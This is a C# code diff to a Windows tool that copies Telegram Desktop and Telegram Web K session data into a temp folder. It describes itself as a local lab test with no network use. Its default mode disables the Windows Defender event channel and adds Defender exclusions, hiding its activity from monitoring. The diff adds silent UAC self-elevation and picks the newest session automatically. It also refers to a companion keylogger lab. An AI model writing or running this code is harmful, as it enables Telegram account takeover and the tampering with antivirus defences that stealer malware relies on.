@@ -9,15 +9,19 @@ using System.Security.Principal;
 using System.Text;
 using System.Text.RegularExpressions;
 using System.Threading;
+using System.Threading.Tasks;
 using System.Windows.Forms;
 using Microsoft.Win32;
 
-// Lab test: copy the local Telegram Desktop (MSIX/UWP) session data to a local temp folder
-// and verify the copy hash-by-hash. Local only - no network, no exfiltration.
-//   /raw     -> no Defender evasion at all (plain copy)            -> status_raw.txt
+// Lab test: copy the local Telegram Desktop or Telegram Web K session data to a local
+// temp folder and verify the copy hash-by-hash. Local only - no network, no exfiltration.
+//   /auto    -> auto-detect Telegram Desktop tdata or Web K profile (newest wins)
+//   /web     -> Telegram Web K browser profile                       -> status_web*.txt
+//   /raw     -> no Defender evasion at all (plain copy)
 //   default  -> same evasion chain as the keylogger lab (disable
 //               Defender Operational channel while adding/removing
-//               exclusions for the tool folder + output folder)  -> status.txt
+//               exclusions for the tool folder + output folder); asInvoker
+//               binaries auto-elevate via UAC for this mode only.
 // The copied folder is left in place for external verification and is deleted manually afterwards.
 class TelegramSessionCopy
 {
@@ -40,6 +44,12 @@ class TelegramSessionCopy
     {
         public string Path, Browser;
         public DateTime Stamp;
+    }
+
+    private class FileCopy
+    {
+        public string Src, Dst;
+        public FileCopy(string src, string dst) { Src = src; Dst = dst; }
     }
 
     private static List<BrowserRoot> BrowserRoots()
@@ -238,17 +248,33 @@ class TelegramSessionCopy
 
     private static string ResolveSource(string explicitSrc)
     {
+        _desktopCandidates = "";
         if (!string.IsNullOrEmpty(explicitSrc)) return explicitSrc;
         List<string> candidates = CandidateSources();
+        string best = null;
+        DateTime bestStamp = DateTime.MinValue;
+        List<string> desc = new List<string>();
         foreach (string c in candidates)
-            if (Directory.Exists(c)) return c;
+        {
+            if (!Directory.Exists(c)) continue;
+            DateTime stamp = LatestWriteUtc(c);
+            desc.Add(c + "@" + stamp.ToString("yyyyMMddHHmmss"));
+            if (best == null || stamp > bestStamp)
+            {
+                best = c;
+                bestStamp = stamp;
+            }
+        }
+        _desktopCandidates = string.Join("|", desc.ToArray());
+        if (best != null) return best;
         return candidates.Count > 0 ? candidates[0] : "";
     }
 
     private static string _dir, _exePath, _statusPath, _src, _outRoot, _outDir, _mode = "evade", _kind = "tdata", _state = "init", _error = "", _items = "";
-    private static string _browserName = "", _webProfile = "", _webCandidates = "";
+    private static string _browserName = "", _webProfile = "", _webCandidates = "", _desktopCandidates = "";
     private static readonly List<string> _trace = new List<string>();
-    private static bool _admin, _evade;
+    private static readonly object _traceLock = new object();
+    private static bool _admin, _evade, _auto;
     private static int _files = 0, _matched = 0, _mismatched = 0;
     private static long _bytes = 0, _durationMs = 0;
     private static int _exclCountBefore = -1, _exclCountAfter = -1, _evt5007Before = -1, _evt5007After = -1;
@@ -257,7 +283,7 @@ class TelegramSessionCopy
 
     private static void Trace(string msg)
     {
-        _trace.Add(DateTime.Now.ToString("HH:mm:ss") + " " + msg);
+        lock (_traceLock) { _trace.Add(DateTime.Now.ToString("HH:mm:ss") + " " + msg); }
     }
 
     private static string RunHidden(string file, string args, out int exitCode)
@@ -408,23 +434,20 @@ class TelegramSessionCopy
             cs.FlushFinalBlock();
             h1 = Hex(sha.Hash);
         }
-        _files++;
-        _bytes += n;
+        Interlocked.Increment(ref _files);
+        Interlocked.Add(ref _bytes, n);
         string h2 = Sha256Hex(dp);
-        if (h1 == h2) _matched++;
+        if (h1 == h2) Interlocked.Increment(ref _matched);
         else
         {
-            _mismatched++;
+            Interlocked.Increment(ref _mismatched);
             Trace("hash mismatch: " + sp);
         }
     }
 
-    private static void CopyDir(string sp, string dp)
-    {
-        CopyDir(sp, dp, false);
-    }
-
-    private static void CopyDir(string sp, string dp, bool skipLevelDbLock)
+    // Walk the source tree once, create the destination directories and queue
+    // every file. The queued files are then copied in parallel.
+    private static void CollectDir(string sp, string dp, bool skipLevelDbLock, List<FileCopy> list)
     {
         if (!Directory.Exists(dp)) Directory.CreateDirectory(dp);
         foreach (string f in Directory.GetFiles(sp))
@@ -437,10 +460,26 @@ class TelegramSessionCopy
                 Trace("skip locked file: " + f);
                 continue;
             }
-            CopyFile(f, Path.Combine(dp, name));
+            list.Add(new FileCopy(f, Path.Combine(dp, name)));
         }
         foreach (string d in Directory.GetDirectories(sp))
-            CopyDir(d, Path.Combine(dp, Path.GetFileName(d)), skipLevelDbLock);
+            CollectDir(d, Path.Combine(dp, Path.GetFileName(d)), skipLevelDbLock, list);
+    }
+
+    private static void RunCopies(List<FileCopy> files)
+    {
+        if (files.Count == 0) return;
+        int degree = Math.Min(4, Environment.ProcessorCount);
+        if (degree < 1) degree = 1;
+        if (files.Count == 1 || degree == 1)
+        {
+            foreach (FileCopy fc in files) CopyFile(fc.Src, fc.Dst);
+            return;
+        }
+        ParallelOptions po = new ParallelOptions();
+        po.MaxDegreeOfParallelism = degree;
+        Parallel.ForEach(files, po, delegate(FileCopy fc) { CopyFile(fc.Src, fc.Dst); });
+        Trace("parallel copy: files=" + files.Count + " workers=" + degree);
     }
 
     private static void CopySession()
@@ -469,18 +508,22 @@ class TelegramSessionCopy
             _items = string.Join(",", items.ToArray());
             Trace("session items: " + _items);
 
+            List<FileCopy> files = new List<FileCopy>();
             foreach (string name in items)
             {
                 string sp = Path.Combine(_src, name);
                 string dp = Path.Combine(_outDir, name);
-                if (Directory.Exists(sp)) CopyDir(sp, dp);
-                else if (File.Exists(sp)) CopyFile(sp, dp);
+                if (Directory.Exists(sp)) CollectDir(sp, dp, false, files);
+                else if (File.Exists(sp)) files.Add(new FileCopy(sp, dp));
             }
+            RunCopies(files);
             _state = _mismatched == 0 ? "copied" : "copied_with_mismatch";
             Trace("copy done files=" + _files + " matched=" + _matched + " mismatch=" + _mismatched + " bytes=" + _bytes);
         }
         catch (Exception ex)
         {
+            AggregateException agg = ex as AggregateException;
+            if (agg != null && agg.InnerExceptions.Count > 0) ex = agg.InnerExceptions[0];
             _state = "copy_error";
             _error = ex.GetType().Name + ": " + ex.Message;
             Trace("copy error: " + ex.Message);
@@ -512,18 +555,20 @@ class TelegramSessionCopy
             string defaultDir = Path.Combine(_outDir, "Default");
             List<string> items = new List<string>();
 
-            CopyDir(LocalStorageDir(_webProfile), Path.Combine(defaultDir, "Local Storage", "leveldb"), true);
+            List<FileCopy> files = new List<FileCopy>();
+            CollectDir(LocalStorageDir(_webProfile), Path.Combine(defaultDir, "Local Storage", "leveldb"), true, files);
             items.Add("Local Storage\\leveldb");
 
-            CopyDir(IdbLevelDir(_webProfile), Path.Combine(defaultDir, "IndexedDB", "https_web.telegram.org_0.indexeddb.leveldb"), true);
+            CollectDir(IdbLevelDir(_webProfile), Path.Combine(defaultDir, "IndexedDB", "https_web.telegram.org_0.indexeddb.leveldb"), true, files);
             items.Add("IndexedDB\\https_web.telegram.org_0.indexeddb.leveldb");
 
             string blobSrc = IdbBlobDir(_webProfile);
             if (Directory.Exists(blobSrc))
             {
-                CopyDir(blobSrc, Path.Combine(defaultDir, "IndexedDB", "https_web.telegram.org_0.indexeddb.blob"), true);
+                CollectDir(blobSrc, Path.Combine(defaultDir, "IndexedDB", "https_web.telegram.org_0.indexeddb.blob"), true, files);
                 items.Add("IndexedDB\\https_web.telegram.org_0.indexeddb.blob");
             }
+            RunCopies(files);
 
             _items = string.Join(",", items.ToArray());
             Trace("web items: " + _items + " profile=" + _webProfile + " browser=" + _browserName);
@@ -532,6 +577,8 @@ class TelegramSessionCopy
         }
         catch (Exception ex)
         {
+            AggregateException agg = ex as AggregateException;
+            if (agg != null && agg.InnerExceptions.Count > 0) ex = agg.InnerExceptions[0];
             _state = "copy_error";
             _error = ex.GetType().Name + ": " + ex.Message;
             Trace("copy error: " + ex.Message);
@@ -550,6 +597,7 @@ class TelegramSessionCopy
         sb.AppendLine("state: " + _state);
         sb.AppendLine("kind: " + _kind);
         sb.AppendLine("mode: " + _mode);
+        sb.AppendLine("auto: " + _auto);
         sb.AppendLine("time: " + DateTime.Now.ToString("yyyy-MM-dd HH:mm:ss"));
         sb.AppendLine("exe: " + _exePath);
         sb.AppendLine("pid: " + Process.GetCurrentProcess().Id);
@@ -559,6 +607,7 @@ class TelegramSessionCopy
         sb.AppendLine("browser: " + _browserName);
         sb.AppendLine("web_profile: " + _webProfile);
         sb.AppendLine("web_candidates: " + _webCandidates);
+        sb.AppendLine("desktop_candidates: " + _desktopCandidates);
         sb.AppendLine("session_items: " + _items);
         sb.AppendLine("files_copied: " + _files);
         sb.AppendLine("files_hash_matched: " + _matched);
@@ -601,12 +650,44 @@ class TelegramSessionCopy
         return 1;
     }
 
+    private static bool TryElevate(string[] args, out int exitCode)
+    {
+        exitCode = 1;
+        try
+        {
+            StringBuilder sb = new StringBuilder();
+            foreach (string a in args)
+            {
+                if (string.IsNullOrEmpty(a)) continue;
+                if (sb.Length > 0) sb.Append(' ');
+                sb.Append('"').Append(a.Replace("\"", "\\\"")).Append('"');
+            }
+            // A plain double-click has no arguments; the elevated child must
+            // still run in auto mode instead of falling back to Desktop-only.
+            if (sb.Length == 0) sb.Append("/auto");
+            sb.Append(" /elevated");
+            ProcessStartInfo psi = new ProcessStartInfo(_exePath, sb.ToString());
+            psi.UseShellExecute = true;
+            psi.Verb = "runas";
+            psi.WindowStyle = ProcessWindowStyle.Hidden;
+            Process p = Process.Start(psi);
+            if (p == null) return false;
+            p.WaitForExit();
+            exitCode = p.ExitCode;
+            return true;
+        }
+        catch
+        {
+            return false;
+        }
+    }
+
     [STAThread]
     private static int Main(string[] args)
     {
         _dir = AppDomain.CurrentDomain.BaseDirectory.TrimEnd(Path.DirectorySeparatorChar);
         _exePath = Process.GetCurrentProcess().MainModule.FileName;
-        bool raw = false, web = false;
+        bool raw = false, web = false, auto = (args.Length == 0), elevatedAttempt = false;
         string explicitSrc = null;
         string explicitProfile = null;
         foreach (string a in args)
@@ -616,6 +697,8 @@ class TelegramSessionCopy
             string tl = t.ToLowerInvariant();
             if (tl == "/raw" || tl == "-raw" || tl == "raw") raw = true;
             else if (tl == "/web" || tl == "-web" || tl == "web") web = true;
+            else if (tl == "/auto" || tl == "-auto" || tl == "auto") auto = true;
+            else if (tl == "/elevated" || tl == "-elevated") elevatedAttempt = true;
             else if (t[0] != '/' && t[0] != '-')
             {
                 try
@@ -638,21 +721,8 @@ class TelegramSessionCopy
         }
         _evade = !raw;
         _mode = _evade ? "evade" : "raw";
-        _kind = web ? "web" : "tdata";
+        _auto = auto && !web;
         _outRoot = DefaultOutRoot;
-        if (web)
-        {
-            ResolveWebProfile(explicitProfile);
-            _src = _webProfile;
-            _outDir = Path.Combine(_outRoot, _evade ? "tg_web_session_copy" : "tg_web_session_copy_raw");
-            _statusPath = Path.Combine(_dir, _evade ? "status_web.txt" : "status_web_raw.txt");
-        }
-        else
-        {
-            _src = ResolveSource(explicitSrc);
-            _outDir = Path.Combine(_outRoot, _evade ? "tg_session_copy" : "tg_session_copy_raw");
-            _statusPath = Path.Combine(_dir, _evade ? "status.txt" : "status_raw.txt");
-        }
         try { _admin = new WindowsPrincipal(WindowsIdentity.GetCurrent()).IsInRole(WindowsBuiltInRole.Administrator); } catch { }
 
         if (args.Length == 0)
@@ -662,22 +732,77 @@ class TelegramSessionCopy
                 Path.GetFileName(_exePath) + " - Application Error", MessageBoxButtons.OK, MessageBoxIcon.Error);
         }
 
+        // Evasion mode needs administrator rights. asInvoker binaries relaunch
+        // themselves through UAC once; /raw never needs elevation.
+        if (!_admin && _evade && !elevatedAttempt)
+        {
+            int childCode;
+            if (TryElevate(args, out childCode)) return childCode;
+        }
+
+        bool chooseWeb = web;
+        string desktopSrc = null;
+        if (!web && _auto)
+        {
+            if (explicitProfile != null && explicitSrc == null) chooseWeb = true;
+            else if (explicitProfile == null && explicitSrc != null) desktopSrc = explicitSrc;
+            else if (explicitProfile != null) chooseWeb = true;
+            else
+            {
+                ResolveWebProfile(null);
+                desktopSrc = ResolveSource(null);
+                DateTime webStamp = _webProfile.Length > 0 ? WebStamp(_webProfile) : DateTime.MinValue;
+                DateTime deskStamp = Directory.Exists(desktopSrc) ? LatestWriteUtc(desktopSrc) : DateTime.MinValue;
+                bool webOk = _webProfile.Length > 0;
+                bool deskOk = Directory.Exists(desktopSrc);
+                chooseWeb = webOk && (!deskOk || webStamp > deskStamp);
+                Trace("auto scan: web=" + (webOk ? _webProfile + "@" + webStamp.ToString("yyyyMMddHHmmss") : "none") +
+                      " desktop=" + (deskOk ? desktopSrc + "@" + deskStamp.ToString("yyyyMMddHHmmss") : "none") +
+                      " -> " + (chooseWeb ? "web" : "tdata"));
+                if (chooseWeb) desktopSrc = null;
+                else
+                {
+                    _webProfile = "";
+                    _browserName = "";
+                    _webCandidates = "";
+                }
+            }
+        }
+
+        if (chooseWeb)
+        {
+            if (_webProfile.Length == 0) ResolveWebProfile(explicitProfile);
+            _kind = "web";
+            _src = _webProfile;
+            _outDir = Path.Combine(_outRoot, _evade ? "tg_web_session_copy" : "tg_web_session_copy_raw");
+            _statusPath = Path.Combine(_dir, _evade ? "status_web.txt" : "status_web_raw.txt");
+        }
+        else
+        {
+            if (desktopSrc == null) desktopSrc = ResolveSource(explicitSrc);
+            _kind = "tdata";
+            _src = desktopSrc;
+            _outDir = Path.Combine(_outRoot, _evade ? "tg_session_copy" : "tg_session_copy_raw");
+            _statusPath = Path.Combine(_dir, _evade ? "status.txt" : "status_raw.txt");
+        }
+
+        if (!_admin && _evade)
+        {
+            _state = "not_admin";
+            WriteStatus();
+            return 4;
+        }
+
         bool createdNew;
         Mutex mutex = new Mutex(true, MutexName, out createdNew);
         if (!createdNew) return 5;
         try
         {
-            Trace("start kind=" + _kind + " mode=" + _mode + " exe=" + _exePath + " admin=" + _admin);
-            if (web)
+            Trace("start kind=" + _kind + " mode=" + _mode + " auto=" + _auto + " exe=" + _exePath + " admin=" + _admin);
+            if (_kind == "web")
                 Trace("web source profile=" + _webProfile + " browser=" + _browserName + " explicit=" + (explicitProfile != null) + " candidates=" + _webCandidates);
             else
-                Trace("source=" + _src + " explicit=" + (explicitSrc != null) + " candidates=" + string.Join("|", CandidateSources().ToArray()));
-            if (!_admin && _evade)
-            {
-                _state = "not_admin";
-                WriteStatus();
-                return 4;
-            }
+                Trace("source=" + _src + " explicit=" + (explicitSrc != null) + " candidates=" + _desktopCandidates);
 
             _chanBefore = ChannelEnabled();
             _exclCountBefore = CountPathExclusions();
@@ -702,7 +827,7 @@ class TelegramSessionCopy
                 Trace("exclusion listed dir=" + _exclListed + " out=" + _exclListedOut);
             }
 
-            if (web) CopyWebSession();
+            if (_kind == "web") CopyWebSession();
             else CopySession();
 
             if (_evade)
